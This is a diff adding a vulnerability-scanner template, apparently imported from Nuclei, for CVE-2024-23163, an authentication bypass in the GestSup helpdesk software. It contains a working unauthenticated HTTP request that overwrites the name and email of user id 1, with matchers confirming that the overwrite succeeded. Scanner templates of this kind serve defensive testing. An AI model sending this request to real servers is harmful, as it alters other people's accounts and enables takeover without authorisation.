@@ -1,0 +1,50 @@
+id: gestsup-account-takeover
+name: GestSup - Account Takeover
+author: eeche,chae1xx1os,persona-twotwo,soonghee2,gy741
+severity: critical
+description: GestSup contains an authentication bypass vulnerability allowing attackers to take over user accounts, leading to full compromise including data disclosure and modification.
+tags:
+- account-takeover
+- gestsup
+- vuln
+- nuclei
+references:
+- https://www.synacktiv.com/advisories/multiple-vulnerabilities-on-gestsup-3244
+- https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2024-23163
+- https://doc.gestsup.fr/install/
+info:
+  cwe-id: CWE-287
+  cvss-score: 9.8
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+  remediation: Apply necessary security patches or updates provided by the vendor to secure the ticket_user_db.php endpoint and ensure proper authentication checks are in place.
+  imported-from: nuclei
+variables:
+  randstr: a85Yey9T8Y7eFC8Z
+  email: a85Yey9T8Y7eFC8Z@ytxnk.com
+  firstname: TjOwP
+  lastname: 7bRg8
+requests:
+- raw:
+  - 'POST /ajax/ticket_user_db.php HTTP/1.1
+
+    Host: {{Host}}
+
+    X-Requested-With: xmlhttprequest
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    modifyuser=1&lastname=7bRg8&firstname=TjOwP&phone=&mobile=&mail=a85Yey9T8Y7eFC8Z@ytxnk.com&company=111&id=1'
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '{"status":"success'
+    - firstname":"TjOwP","lastname":"7bRg8
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
